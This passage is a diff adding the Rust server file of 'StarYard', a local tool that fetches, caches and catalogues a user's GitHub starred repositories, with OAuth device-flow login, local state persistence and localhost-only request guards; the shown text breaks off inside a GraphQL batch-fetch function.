@@ -1,0 +1,1882 @@
+// StarYard — your GitHub stars, organized into a catalog by purpose.
+//
+// One native binary, no Electron, no account, no telemetry.
+// The Rust server fetches + enriches repos from the GitHub API,
+// auto-categorizes them (AI, Emulation, Dev Tools, ...), and serves
+// an embedded catalog UI. Your token (if you give one) is only ever
+// forwarded to api.github.com and stored in your browser's localStorage.
+
+use serde::Serialize;
+use serde_json::{json, Value};
+use std::collections::HashMap;
+use std::io::Read;
+use std::collections::HashSet;
+use std::sync::atomic::{AtomicUsize, Ordering};
+use std::sync::{Arc, Mutex, OnceLock};
+use std::time::{Duration, Instant};
+use tiny_http::{Header, Method, Response, Server, StatusCode};
+
+// The UI is embedded at compile time — the shipped binary is fully self-contained.
+const INDEX_HTML: &str = include_str!("../static/index.html.tmpl");
+const CACHE_TTL: Duration = Duration::from_secs(3600);
+const MAX_STARRED_PAGES: u32 = 10; // 100/page -> up to 1,000 starred repos
+const MAX_LIST_REPOS: usize = 500;
+const MAX_CACHE_ENTRIES: usize = 512;
+const MAX_HANDLERS: usize = 32;
+static ACTIVE_HANDLERS: AtomicUsize = AtomicUsize::new(0);
+
+type Cache = Arc<Mutex<HashMap<String, (Instant, Value)>>>;
+
+#[derive(Serialize, Clone)]
+struct Repo {
+    id: u64,
+    full_name: String,
+    name: String,
+    owner: String,
+    avatar_url: String,
+    description: String,
+    html_url: String,
+    homepage: String,
+    stars: u64,
+    forks: u64,
+    open_issues: u64,
+    language: String,
+    topics: Vec<String>,
+    license: String,
+    updated_at: String,
+    pushed_at: String,
+    created_at: String,
+    starred_at: Option<String>,
+    archived: bool,
+    fork: bool,
+    category: String,
+}
+
+/// Where persistent state lives: $STARYARD_DATA_DIR, else ~/.staryard.
+/// Holds catalog + notes/tags/status/overrides so they survive browser
+/// clears and follow you between machines. The GitHub token is never
+/// stored here — it stays in the browser.
+fn data_dir() -> std::path::PathBuf {
+    if let Ok(d) = std::env::var("STARYARD_DATA_DIR") {
+        if !d.trim().is_empty() {
+            return std::path::PathBuf::from(d);
+        }
+    }
+    let home = std::env::var("HOME")
+        .or_else(|_| std::env::var("USERPROFILE"))
+        .unwrap_or_else(|_| ".".into());
+    std::path::PathBuf::from(home).join(".staryard")
+}
+
+fn state_path() -> std::path::PathBuf {
+    data_dir().join("state.json")
+}
+
+static STATE_LOCK: Mutex<()> = Mutex::new(());
+
+fn read_state() -> Value {
+    match std::fs::read_to_string(state_path()) {
+        Ok(text) => match serde_json::from_str(&text) {
+            Ok(v) => v,
+            Err(_) => {
+                // Quarantine corrupt state instead of silently treating it as
+                // empty (the next sync would overwrite whatever was in there).
+                let ts = std::time::SystemTime::now()
+                    .duration_since(std::time::UNIX_EPOCH)
+                    .map(|d| d.as_secs()).unwrap_or(0);
+                let quarantine = data_dir().join(format!("state.json.corrupt-{ts}"));
+                let _ = std::fs::rename(state_path(), &quarantine);
+                eprintln!("Warning: corrupt state.json moved to {}", quarantine.display());
+                json!({"empty": true})
+            }
+        },
+        Err(_) => json!({"empty": true}),
+    }
+}
+
+fn write_state(body: &str) -> Result<Value, (u16, String)> {
+    let mut parsed: Value = serde_json::from_str(body)
+        .map_err(|_| (400, "State must be a JSON object.".to_string()))?;
+    let obj = parsed.as_object_mut()
+        .ok_or((400, "State must be a JSON object.".to_string()))?;
+    obj.remove("token"); // never persist credentials server-side
+    obj.entry("schema_version").or_insert(json!(1));
+    let _guard = STATE_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+    let dir = data_dir();
+    std::fs::create_dir_all(&dir)
+        .map_err(|e| (500, format!("Could not create {}: {e}", dir.display())))?;
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = std::fs::set_permissions(&dir, std::fs::Permissions::from_mode(0o700));
+    }
+    // Keep the previous good copy, write to a per-process tmp, fsync, rename.
+    let _ = std::fs::copy(state_path(), dir.join("state.json.bak"));
+    let tmp = dir.join(format!("state.json.tmp-{}", std::process::id()));
+    {
+        use std::io::Write;
+        let mut f = std::fs::File::create(&tmp)
+            .map_err(|e| (500, format!("Could not write state: {e}")))?;
+        f.write_all(parsed.to_string().as_bytes())
+            .map_err(|e| (500, format!("Could not write state: {e}")))?;
+        let _ = f.sync_all();
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = std::fs::set_permissions(&tmp, std::fs::Permissions::from_mode(0o600));
+    }
+    std::fs::rename(&tmp, state_path())
+        .map_err(|e| (500, format!("Could not save state: {e}")))?;
+    Ok(json!({"ok": true, "path": state_path().display().to_string()}))
+}
+
+/// GitHub OAuth device flow (optional). Register a free OAuth app at
+/// github.com/settings/developers, enable "Device flow", then run with
+/// STARYARD_GITHUB_CLIENT_ID=<client id>. No client secret needed; the
+/// resulting token is handed to the browser and never stored server-side.
+fn oauth_client_id() -> Option<String> {
+    std::env::var("STARYARD_GITHUB_CLIENT_ID").ok()
+        .map(|v| v.trim().to_string())
+        .filter(|v| !v.is_empty())
+}
+
+fn github_post_form(url: &str, form: &[(&str, &str)]) -> Result<Value, (u16, String)> {
+    let body: String = form.iter()
+        .map(|(k, v)| format!("{k}={}", url_encode(v)))
+        .collect::<Vec<_>>().join("&");
+    let mut resp = agent().post(url)
+        .header("User-Agent", concat!("StarYard/", env!("CARGO_PKG_VERSION")))
+        .header("Accept", "application/json")
+        .header("Content-Type", "application/x-www-form-urlencoded")
+        .send(body.as_str())
+        .map_err(|e| (502, format!("Could not reach github.com: {e}")))?;
+    resp.body_mut().read_json::<Value>()
+        .map_err(|e| (502, format!("GitHub sent something unreadable: {e}")))
+}
+
+fn url_encode(s: &str) -> String {
+    s.bytes().map(|b| match b {
+        b'A'..=b'Z' | b'a'..=b'z' | b'0'..=b'9' | b'-' | b'_' | b'.' | b'~' => (b as char).to_string(),
+        _ => format!("%{b:02X}"),
+    }).collect()
+}
+
+fn oauth_start() -> Result<Value, (u16, String)> {
+    let client_id = oauth_client_id().ok_or((501,
+        "OAuth is not configured. Register a free OAuth app at github.com/settings/developers (enable Device flow), then restart StarYard with STARYARD_GITHUB_CLIENT_ID=<your client id>.".to_string()))?;
+    let data = github_post_form("https://github.com/login/device/code",
+        &[("client_id", &client_id), ("scope", "read:user")])?;
+    if let Some(err) = data.get("error").and_then(|v| v.as_str()) {
+        return Err((502, format!("GitHub OAuth error: {err}. Check the client id and that Device flow is enabled on the app.")));
+    }
+    Ok(json!({
+        "user_code": data.get("user_code").and_then(|v| v.as_str()).unwrap_or(""),
+        "verification_uri": data.get("verification_uri").and_then(|v| v.as_str()).unwrap_or("https://github.com/login/device"),
+        "device_code": data.get("device_code").and_then(|v| v.as_str()).unwrap_or(""),
+        "expires_in": data.get("expires_in").and_then(|v| v.as_u64()).unwrap_or(900),
+        "interval": data.get("interval").and_then(|v| v.as_u64()).unwrap_or(5),
+    }))
+}
+
+fn oauth_poll(body: &str) -> Result<Value, (u16, String)> {
+    let client_id = oauth_client_id()
+        .ok_or((501, "OAuth is not configured.".to_string()))?;
+    let parsed: Value = serde_json::from_str(body)
+        .map_err(|_| (400, "Send JSON like {\"device_code\": \"…\"}".to_string()))?;
+    let device_code = parsed.get("device_code").and_then(|v| v.as_str()).unwrap_or("");
+    if device_code.is_empty() || device_code.len() > 200 {
+        return Err((400, "Missing device_code.".into()));
+    }
+    let data = github_post_form("https://github.com/login/oauth/access_token", &[
+        ("client_id", &client_id),
+        ("device_code", device_code),
+        ("grant_type", "urn:ietf:params:oauth:grant-type:device_code"),
+    ])?;
+    if let Some(token) = data.get("access_token").and_then(|v| v.as_str()) {
+        return Ok(json!({"status": "ok", "token": token}));
+    }
+    match data.get("error").and_then(|v| v.as_str()).unwrap_or("") {
+        "authorization_pending" => Ok(json!({"status": "pending"})),
+        "slow_down" => Ok(json!({"status": "slow_down",
+            "interval": data.get("interval").and_then(|v| v.as_u64()).unwrap_or(10)})),
+        "expired_token" => Ok(json!({"status": "expired"})),
+        "access_denied" => Ok(json!({"status": "denied"})),
+        other => Err((502, format!("GitHub OAuth error: {other}"))),
+    }
+}
+
+fn main() {
+    let mut port: u16 = std::env::var("PORT")
+        .ok()
+        .and_then(|p| p.parse().ok())
+        .unwrap_or(7878);
+    let args: Vec<String> = std::env::args().collect();
+    // CLI / MCP subcommands read ~/.staryard/state.json directly.
+    if args.len() > 1 && ["search", "list", "show", "stats", "categories", "changes", "mcp"]
+        .contains(&args[1].as_str())
+    {
+        std::process::exit(cli(&args[1..]));
+    }
+    let mut i = 1;
+    while i < args.len() {
+        match args[i].as_str() {
+            "--port" | "-p" if i + 1 < args.len() => {
+                match args[i + 1].parse() { Ok(v) => port = v, Err(_) => eprintln!("Ignoring invalid --port value: {}", args[i + 1]) }
+                i += 2;
+            }
+            "--version" | "-V" => {
+                println!("staryard {}", env!("CARGO_PKG_VERSION"));
+                return;
+            }
+            "--help" | "-h" => {
+                println!("StarYard — your GitHub stars, organized.\n\nUSAGE:\n  staryard [--port 7878]        serve the UI\n  staryard search <query>       search your catalog (operators supported)\n  staryard list [--category X] [--status want] [--limit N]\n  staryard show <owner/repo>    project details + your notes\n  staryard categories|stats|changes\n  staryard mcp                  MCP server over stdio for coding agents\n\nENV:\n  PORT           port to listen on (default 7878)
+  STARYARD_DATA_DIR  where state.json lives (default ~/.staryard)
+  STARYARD_GITHUB_CLIENT_ID  OAuth app client id for Connect GitHub\n  GITHUB_TOKEN   optional token for higher GitHub API rate limits\n                 (or paste one in the UI — it stays in your browser)");
+                return;
+            }
+            _ => i += 1,
+        }
+    }
+
+    if let Err(e) = serve(port) {
+        eprintln!("Could not listen on 127.0.0.1:{port}: {e}");
+        eprintln!("Is another StarYard already running? Try: staryard --port 7879");
+        std::process::exit(1);
+    }
+}
+
+/// Run the StarYard server on 127.0.0.1:`port` forever. Shared by the CLI
+/// binary and the desktop app (which serves the same UI in a native window).
+pub fn serve(port: u16) -> std::io::Result<()> {
+    let addr = format!("127.0.0.1:{port}");
+    let server = Arc::new(Server::http(&addr)
+        .map_err(|e| std::io::Error::new(std::io::ErrorKind::AddrInUse, e.to_string()))?);
+    let cache: Cache = Arc::new(Mutex::new(HashMap::new()));
+
+    println!("⭐ StarYard is running at http://{addr}");
+    println!("   State (catalog, notes, tags) persists in {}", state_path().display());
+    println!("   Enter a GitHub username, or paste a list of repos. Ctrl+C to stop.");
+
+    for request in server.incoming_requests() {
+        if ACTIVE_HANDLERS.fetch_add(1, Ordering::SeqCst) >= MAX_HANDLERS {
+            ACTIVE_HANDLERS.fetch_sub(1, Ordering::SeqCst);
+            let _ = request.respond(
+                json_response(json!({"error": "StarYard is busy — try again in a moment."}))
+                    .with_status_code(StatusCode(503)),
+            );
+            continue;
+        }
+        let cache = Arc::clone(&cache);
+        std::thread::spawn(move || {
+            handle(request, cache);
+            ACTIVE_HANDLERS.fetch_sub(1, Ordering::SeqCst);
+        });
+    }
+    #[allow(unreachable_code)]
+    Ok(())
+}
+
+fn handle(mut req: tiny_http::Request, cache: Cache) {
+    let url = req.url().to_string();
+    let (path, query) = match url.split_once('?') {
+        Some((p, q)) => (p.to_string(), q.to_string()),
+        None => (url.clone(), String::new()),
+    };
+    // Local-only guard: reject DNS-rebinding / cross-site requests. Any site
+    // can POST to 127.0.0.1; a foreign Host or Origin means it isn't our UI.
+    let host_ok = header_value(&req, "host").map(|h| {
+        let h = h.trim().to_lowercase();
+        h == "localhost" || h.starts_with("localhost:")
+            || h == "127.0.0.1" || h.starts_with("127.0.0.1:")
+            || h == "[::1]" || h.starts_with("[::1]:")
+    }).unwrap_or(false);
+    let origin_ok = match header_value(&req, "origin") {
+        None => true,
+        Some(o) => {
+            // Parse scheme://host[:port] exactly — prefix checks would let
+            // http://localhost.evil.example through.
+            let o = o.trim().to_lowercase();
+            match o.strip_prefix("http://") {
+                Some(rest) => {
+                    let host = rest.split('/').next().unwrap_or("");
+                    let host = host.rsplit_once(':')
+                        .filter(|(_, port)| port.chars().all(|c| c.is_ascii_digit()))
+                        .map(|(h, _)| h).unwrap_or(host);
+                    matches!(host, "localhost" | "127.0.0.1" | "[::1]")
+                }
+                None => false,
+            }
+        }
+    };
+    if !host_ok || !origin_ok {
+        let _ = req.respond(
+            json_response(json!({"error": "Forbidden: StarYard only answers its own local UI."}))
+                .with_status_code(StatusCode(403)),
+        );
+        return;
+    }
+    let token = header_value(&req, "x-github-token")
+        .filter(|t| !t.trim().is_empty())
+        .or_else(|| std::env::var("GITHUB_TOKEN").ok().filter(|t| !t.trim().is_empty()))
+        .map(|t| t.trim().to_string())
+        .filter(|t| t.chars().all(|c| c.is_ascii_alphanumeric() || c == '_'));
+
+    let result: Result<Response<std::io::Cursor<Vec<u8>>>, (u16, String)> = match (req.method(), path.as_str()) {
+        (Method::Get, "/") | (Method::Get, "/index.html") | (Method::Head, "/") => Ok(html_response(INDEX_HTML)),
+        (Method::Get, "/api/health") => Ok(json_response(json!({"ok": true, "app": "staryard"}))),
+        (Method::Get, "/api/state") => Ok(json_response(read_state())),
+        (Method::Get, "/api/oauth/status") => Ok(json_response(
+            json!({"configured": oauth_client_id().is_some()}))),
+        (Method::Post, "/api/oauth/start") => oauth_start().map(json_response),
+        (Method::Post, "/api/oauth/poll") => {
+            let mut body = String::new();
+            let _ = req.as_reader().take(10_000).read_to_string(&mut body);
+            oauth_poll(&body).map(json_response)
+        }
+        (Method::Post, "/api/state") => {
+            let ctype = header_value(&req, "content-type").unwrap_or_default();
+            if !ctype.to_lowercase().starts_with("application/json") {
+                Err((415, "Expected application/json.".into()))
+            } else {
+                let mut body = String::new();
+                match req.as_reader().take(16_000_001).read_to_string(&mut body) {
+                    Ok(_) if body.len() > 16_000_000 => {
+                        Err((413, "State is too large (16 MB max).".into()))
+                    }
+                    Ok(_) => write_state(&body).map(json_response),
+                    Err(_) => Err((400, "Could not read the request body.".into())),
+                }
+            }
+        }
+        (Method::Get, "/api/starred") => {
+            let user = query_param(&query, "user").unwrap_or_default();
+            starred(&user, token.as_deref(), &cache).map(json_response)
+        }
+        (Method::Get, "/api/detail") => {
+            let repo = query_param(&query, "repo").unwrap_or_default();
+            detail(&repo, token.as_deref(), &cache).map(json_response)
+        }
+        (Method::Post, "/api/unstar") | (Method::Post, "/api/lists-sync") => {
+            let ctype = header_value(&req, "content-type").unwrap_or_default();
+            if !ctype.to_lowercase().starts_with("application/json") {
+                Err((415, "Expected application/json.".into()))
+            } else {
+                let mut body = String::new();
+                match req.as_reader().take(1_000_001).read_to_string(&mut body) {
+                    Ok(_) if path == "/api/unstar" => unstar(&body, token.as_deref()).map(json_response),
+                    Ok(_) => lists_sync(&body, token.as_deref()).map(json_response),
+                    Err(_) => Err((400, "Could not read the request body.".into())),
+                }
+            }
+        }
+        (Method::Post, "/api/releases") => {
+            let ctype = header_value(&req, "content-type").unwrap_or_default();
+            if !ctype.to_lowercase().starts_with("application/json") {
+                Err((415, "Expected application/json.".into()))
+            } else {
+                let mut body = String::new();
+                match req.as_reader().take(1_000_001).read_to_string(&mut body) {
+                    Ok(_) => releases(&body, token.as_deref()).map(json_response),
+                    Err(_) => Err((400, "Could not read the request body.".into())),
+                }
+            }
+        }
+        (Method::Post, "/api/enrich") => {
+            let ctype = header_value(&req, "content-type").unwrap_or_default();
+            if !ctype.to_lowercase().starts_with("application/json") {
+                Err((415, "Expected application/json.".into()))
+            } else {
+                let mut body = String::new();
+                match req.as_reader().take(1_000_001).read_to_string(&mut body) {
+                    Ok(_) if body.len() > 1_000_000 => {
+                        Err((413, "That list is too large (1 MB max).".into()))
+                    }
+                    Ok(_) => enrich(&body, token.as_deref(), &cache).map(json_response),
+                    Err(_) => Err((400, "Could not read the request body.".into())),
+                }
+            }
+        }
+        (_, "/") | (_, "/index.html") | (_, "/api/health") | (_, "/api/starred")
+        | (_, "/api/detail") | (_, "/api/enrich") | (_, "/api/releases") | (_, "/api/unstar") | (_, "/api/lists-sync") | (_, "/api/state")
+        | (_, "/api/oauth/status") | (_, "/api/oauth/start") | (_, "/api/oauth/poll") => {
+            Err((405, "Method not allowed.".into()))
+        }
+        _ => Err((404, "Not found".into())),
+    };
+
+    let response = match result {
+        Ok(r) => r,
+        Err((code, msg)) => json_response(json!({"error": msg})).with_status_code(StatusCode(code)),
+    };
+    let _ = req.respond(response);
+}
+
+// ---------- GitHub fetching ----------
+
+/// One shared agent: connection pooling across calls. PlatformVerifier checks
+/// certificates against the OS trust store, so StarYard also works behind
+/// corporate/sandboxed proxies with their own CA. Proxy env vars are honored.
+fn agent() -> ureq::Agent {
+    static AGENT: OnceLock<ureq::Agent> = OnceLock::new();
+    AGENT
+        .get_or_init(|| {
+            let mut builder = ureq::Agent::config_builder()
+                .timeout_global(Some(Duration::from_secs(30)))
+                .http_status_as_error(false)
+                .tls_config(
+                    ureq::tls::TlsConfig::builder()
+                        .root_certs(ureq::tls::RootCerts::PlatformVerifier)
+                        .build(),
+                );
+            let proxy_url = std::env::var("HTTPS_PROXY")
+                .or_else(|_| std::env::var("https_proxy"))
+                .or_else(|_| std::env::var("ALL_PROXY"))
+                .or_else(|_| std::env::var("all_proxy"));
+            if let Ok(proxy_url) = proxy_url {
+                match ureq::Proxy::new(&proxy_url) {
+                    Ok(proxy) => builder = builder.proxy(Some(proxy)),
+                    Err(e) => eprintln!("Warning: ignoring unparseable proxy URL: {e}"),
+                }
+            }
+            builder.build().into()
+        })
+        .clone()
+}
+
+/// ETag cache: GitHub 304 responses to authorized conditional requests don't
+/// count against the rate limit, so repeat refreshes are near-free. Persisted
+/// in ~/.staryard/cache.json (0600) so it survives restarts. Keyed by URL +
+/// a hash of the token, so private data never crosses accounts.
+struct EtagEntry { etag: String, body: Value, at: Instant }
+fn etag_cache() -> &'static Mutex<HashMap<String, EtagEntry>> {
+    static CACHE: OnceLock<Mutex<HashMap<String, EtagEntry>>> = OnceLock::new();
+    CACHE.get_or_init(|| {
+        let mut map = HashMap::new();
+        if let Ok(text) = std::fs::read_to_string(data_dir().join("cache.json")) {
+            if let Ok(Value::Object(obj)) = serde_json::from_str::<Value>(&text) {
+                for (k, v) in obj {
+                    if let (Some(etag), Some(body)) =
+                        (v.get("etag").and_then(|e| e.as_str()), v.get("body"))
+                    {
+                        map.insert(k, EtagEntry {
+                            etag: etag.to_string(), body: body.clone(),
+                            // Loaded entries revalidate on first use.
+                            at: Instant::now() - CACHE_TTL,
+                        });
+                    }
+                }
+            }
+        }
+        Mutex::new(map)
+    })
+}
+fn etag_key(url: &str, token: Option<&str>) -> String {
+    use std::collections::hash_map::DefaultHasher;
+    use std::hash::{Hash, Hasher};
+    let mut h = DefaultHasher::new();
+    token.unwrap_or("").hash(&mut h);
+    format!("{url}#{:x}", h.finish())
+}
+fn save_etag_cache() {
+    static LAST: OnceLock<Mutex<Instant>> = OnceLock::new();
+    let last = LAST.get_or_init(|| Mutex::new(Instant::now() - Duration::from_secs(60)));
+    if let Ok(mut t) = last.lock() {
+        if t.elapsed() < Duration::from_secs(5) { return; }
+        *t = Instant::now();
+    }
+    if let Ok(map) = etag_cache().lock() {
+        let obj: serde_json::Map<String, Value> = map.iter()
+            .map(|(k, e)| (k.clone(), json!({"etag": e.etag, "body": e.body})))
+            .collect();
+        let dir = data_dir();
+        if std::fs::create_dir_all(&dir).is_ok() {
+            let tmp = dir.join(format!("cache.json.tmp-{}", std::process::id()));
+            if std::fs::write(&tmp, Value::Object(obj).to_string()).is_ok() {
+                #[cfg(unix)]
+                {
+                    use std::os::unix::fs::PermissionsExt;
+                    let _ = std::fs::set_permissions(&tmp,
+                        std::fs::Permissions::from_mode(0o600));
+                }
+                let _ = std::fs::rename(&tmp, dir.join("cache.json"));
+            }
+        }
+    }
+}
+
+fn github_get(url: &str, token: Option<&str>, star_json: bool) -> Result<Value, (u16, String)> {
+    let agent = agent();
+    let key = etag_key(url, token);
+    let cached_etag = {
+        let map = etag_cache().lock().unwrap_or_else(|e| e.into_inner());
+        match map.get(&key) {
+            Some(e) if e.at.elapsed() < CACHE_TTL => return Ok(e.body.clone()),
+            Some(e) => Some(e.etag.clone()),
+            None => None,
+        }
+    };
+
+    let accept = if star_json {
+        "application/vnd.github.star+json"
+    } else {
+        "application/vnd.github+json"
+    };
+    let mut request = agent
+        .get(url)
+        .header("User-Agent", concat!("StarYard/", env!("CARGO_PKG_VERSION")))
+        .header("Accept", accept)
+        .header("X-GitHub-Api-Version", "2022-11-28");
+    if let Some(t) = token {
+        request = request.header("Authorization", &format!("Bearer {}", t.trim()));
+    }
+    if let Some(etag) = &cached_etag {
+        request = request.header("If-None-Match", etag);
+    }
+
+    let mut resp = request
+        .call()
+        .map_err(|e| (502, format!("Could not reach api.github.com: {e}")))?;
+    let code = resp.status().as_u16();
+    if code == 304 {
+        let mut map = etag_cache().lock().unwrap_or_else(|e| e.into_inner());
+        if let Some(e) = map.get_mut(&key) {
+            e.at = Instant::now();
+            return Ok(e.body.clone());
+        }
+    }
+    if (200..300).contains(&code) {
+        let etag = resp.headers().get("etag")
+            .and_then(|v| v.to_str().ok()).map(String::from);
+        let body = resp
+            .body_mut()
+            .read_json::<Value>()
+            .map_err(|e| (502, format!("GitHub sent something unreadable: {e}")))?;
+        if let Some(etag) = etag {
+            if let Ok(mut map) = etag_cache().lock() {
+                if map.len() > 2000 { map.clear(); }
+                map.insert(key, EtagEntry { etag, body: body.clone(), at: Instant::now() });
+            }
+            save_etag_cache();
+        }
+        return Ok(body);
+    }
+    let remaining = resp
+        .headers()
+        .get("x-ratelimit-remaining")
+        .and_then(|v| v.to_str().ok())
+        .unwrap_or("?")
+        .to_string();
+    let msg = match code {
+        404 => "Not found on GitHub (check the username / repo name).".to_string(),
+        401 => "GitHub rejected that token. Check it, or clear it and go tokenless.".to_string(),
+        403 | 429 if remaining == "0" => {
+            let reset = resp.headers().get("x-ratelimit-reset")
+                .and_then(|v| v.to_str().ok())
+                .and_then(|v| v.parse::<i64>().ok())
+                .map(|epoch| {
+                    let now = std::time::SystemTime::now()
+                        .duration_since(std::time::UNIX_EPOCH)
+                        .map(|d| d.as_secs() as i64).unwrap_or(0);
+                    let mins = ((epoch - now).max(0) + 59) / 60;
+                    format!(" It resets in about {mins} minute(s).")
+                })
+                .unwrap_or_default();
+            format!("GitHub API rate limit hit.{reset} Add a free GitHub token in the UI (Settings \u{2192} Developer settings \u{2192} Personal access tokens, no scopes needed for public data) to raise it from 60 to 5,000 requests/hour.")
+        }
+        _ => format!("GitHub API error {code}."),
+    };
+    Err((code, msg))
+}
+
+
+/// GET a GitHub endpoint as raw text (for README markdown).
+fn github_get_text(url: &str, token: Option<&str>, accept: &str) -> Result<String, (u16, String)> {
+    let agent = agent();
+    let mut request = agent
+        .get(url)
+        .header("User-Agent", concat!("StarYard/", env!("CARGO_PKG_VERSION")))
+        .header("Accept", accept)
+        .header("X-GitHub-Api-Version", "2022-11-28");
+    if let Some(tok) = token {
+        request = request.header("Authorization", &format!("Bearer {}", tok.trim()));
+    }
+    let mut resp = request
+        .call()
+        .map_err(|e| (502, format!("Could not reach api.github.com: {e}")))?;
+    let code = resp.status().as_u16();
+    if (200..300).contains(&code) {
+        resp.body_mut()
+            .read_to_string()
+            .map_err(|e| (502, format!("GitHub sent something unreadable: {e}")))
+    } else {
+        Err((code, format!("GitHub API error {code}.")))
+    }
+}
+
+/// Pull likely install commands out of README text.
+fn detect_install_commands(readme: &str) -> Vec<String> {
+    const PREFIXES: &[&str] = &[
+        "brew install", "cargo install", "docker run", "docker pull",
+        "npm install -g", "npm i -g", "pip install", "pipx install",
+        "go install", "apt install", "apt-get install", "pacman -S",
+        "yay -S", "paru -S", "flatpak install", "snap install",
+        "gem install", "composer require", "winget install", "scoop install",
+        "choco install", "nix-env -i", "uv tool install", "deno install",
+    ];
+    let mut out: Vec<String> = Vec::new();
+    for line in readme.lines() {
+        let clean = line.trim().trim_start_matches(['$', '>', '#', ' ', '`']);
+        for prefix in PREFIXES {
+            // Never surface a command with shell metacharacters — READMEs are
+            // untrusted and this ends up behind a Copy button.
+            let safe = !clean.contains([';', '&', '|', '$', '`', '>', '<', '(', ')', '{', '}', '\\', '\n']);
+            if safe && clean.starts_with(prefix) && clean.len() < 160 {
+                let cmd = clean.trim_end_matches('`').to_string();
+                if !out.contains(&cmd) {
+                    out.push(cmd);
+                }
+            }
+        }
+        if out.len() >= 6 {
+            break;
+        }
+    }
+    out
+}
+
+/// GET /api/detail?repo=owner/repo — README excerpt, latest release, install commands.
+fn detail(repo_ref: &str, token: Option<&str>, cache: &Cache) -> Result<Value, (u16, String)> {
+    let name = parse_repo_ref(repo_ref)
+        .ok_or((400, "Use ?repo=owner/repo".to_string()))?;
+    let cache_key = etag_key(&format!("detail:{}", name.to_lowercase()), token);
+    if let Some(v) = cached(cache, &cache_key) {
+        return Ok(v);
+    }
+
+    // A 404 README just means no README; rate limits / missing repos are real
+    // errors and must not be cached as an empty success.
+    let readme = match github_get_text(
+        &format!("https://api.github.com/repos/{name}/readme"),
+        token,
+        "application/vnd.github.raw+json",
+    ) {
+        Ok(text) => text,
+        Err((404, _)) => String::new(),
+        Err(e) => return Err(e),
+    };
+    let install = detect_install_commands(&readme);
+    // Excerpt: first ~6,000 bytes, cut at a line boundary (char-boundary safe).
+    let excerpt = if readme.len() > 6000 {
+        let end = readme.floor_char_boundary(6000);
+        let cut = readme[..end].rfind('\n').unwrap_or(end);
+        format!("{}\n\n…", &readme[..cut])
+    } else {
+        readme.clone()
+    };
+
+    let release_result = github_get(
+        &format!("https://api.github.com/repos/{name}/releases/latest"),
+        token,
+        false,
+    );
+    let release_ok = matches!(&release_result, Ok(_)) || matches!(&release_result, Err((404, _)));
+    let release = release_result
+    .ok()
+    .map(|r| {
+        json!({
+            "tag": r.get("tag_name").and_then(|v| v.as_str()).unwrap_or(""),
+            "name": r.get("name").and_then(|v| v.as_str()).unwrap_or(""),
+            "published_at": r.get("published_at").and_then(|v| v.as_str()).unwrap_or(""),
+            "url": r.get("html_url").and_then(|v| v.as_str()).unwrap_or(""),
+        })
+    });
+
+    let out = json!({
+        "full_name": name,
+        "clone_url": format!("https://github.com/{name}.git"),
+        "readme_excerpt": excerpt,
+        "install_commands": install,
+        "release": release,
+    });
+    if release_ok {
+        store(cache, cache_key, out.clone());
+    }
+    Ok(out)
+}
+
+fn cached(cache: &Cache, key: &str) -> Option<Value> {
+    let map = cache.lock().ok()?;
+    let (at, value) = map.get(key)?;
+    if at.elapsed() < CACHE_TTL {
+        Some(value.clone())
+    } else {
+        None
+    }
+}
+
+fn store(cache: &Cache, key: String, value: Value) {
+    if let Ok(mut map) = cache.lock() {
+        map.retain(|_, (at, _)| at.elapsed() < CACHE_TTL);
+        while map.len() >= MAX_CACHE_ENTRIES {
+            let oldest = map.iter().min_by_key(|(_, (at, _))| *at).map(|(k, _)| k.clone());
+            match oldest {
+                Some(k) => { map.remove(&k); }
+                None => break,
+            }
+        }
+        map.insert(key, (Instant::now(), value));
+    }
+}
+
+/// GET /api/starred?user=NAME — every repo that user has starred, enriched.
+fn starred(user: &str, token: Option<&str>, cache: &Cache) -> Result<Value, (u16, String)> {
+    let user = user.trim().trim_start_matches('@');
+    if user.is_empty() || user.len() > 39 || user.starts_with('-') || user.ends_with('-')
+        || !user.chars().all(|c| c.is_ascii_alphanumeric() || c == '-')
+    {
+        return Err((400, "Enter a valid GitHub username.".into()));
+    }
+    let cache_key = etag_key(&format!("starred:{}", user.to_lowercase()), token);
+    if let Some(v) = cached(cache, &cache_key) {
+        return Ok(v);
+    }
+
+    let mut repos: Vec<Repo> = Vec::new();
+    let mut truncated = false;
+    for page in 1..=MAX_STARRED_PAGES {
+        let url = format!(
+            "https://api.github.com/users/{user}/starred?per_page=100&page={page}&sort=created&direction=desc"
+        );
+        let data = github_get(&url, token, true)?;
+        let items = data.as_array().cloned()
+            .ok_or((502, "GitHub sent an unexpected response shape.".to_string()))?;
+        if items.is_empty() {
+            break;
+        }
+        for item in &items {
+            // star+json wraps each repo: {starred_at, repo: {...}}
+            if let Some(repo) = item.get("repo") {
+                let starred_at = item.get("starred_at").and_then(|v| v.as_str()).map(String::from);
+                repos.push(to_repo(repo, starred_at));
+            } else {
+                repos.push(to_repo(item, None));
+            }
+        }
+        if items.len() < 100 {
+            break;
+        }
+        if page == MAX_STARRED_PAGES {
+            truncated = true; // a full last page means there may be more
+        }
+    }
+
+    let out = json!({
+        "source": format!("starred by @{user}"),
+        "count": repos.len(),
+        "truncated": truncated,
+        "repos": repos,
+    });
+    store(cache, cache_key, out.clone());
+    Ok(out)
+}
+
+/// GraphQL batch fetch: ~50 repos per request when a token is present,
+/// vs one REST call each. Returns None on any failure (caller falls back).
+fn enrich_graphql(names: &[String], token: &str) -> Option<Vec<Repo>> {
+    let mut out: Vec<Repo> = Vec::new();
+    for chunk in names.chunks(50) {
+        let mut query = String::from("query {");
+        for (i, name) in chunk.iter().enumerate() {
+            let (owner, repo) = name.split_once('/')?;
+            query.push_str(&format!(
+                " r{i}: repository(owner: {owner:?}, name: {repo:?}) {{ databaseId nameWithOwner name description url homepageUrl stargazerCount forkCount isArchived isFork pushedAt createdAt primaryLanguage {{ name }} licenseInfo {{ spdxId }} owner {{ login avatarUrl }} repositoryTopics(first: 20) {{ nodes {{ topic {{ name }} }} }} }}"
+            ));
+        }
+        query.push('}');
+        let agent = agent();
+        let mut resp = agent
+            .post("https://api.github.com/graphql")
+            .header("User-Agent", concat!("StarYard/", env!("CARGO_PKG_VERSION")))
+            .header("Authorization", &format!("Bearer {}", token.trim()))
+            .send_json(json!({"query": query}))
+            .ok()?;
+        if resp.status().as_u16() != 200 {
+            return None;
+        }
+        let body: Value = resp.body_mut().read_json().ok()?;
+        let data = body.get("data")?;
+        for i in 0..chunk.len() {
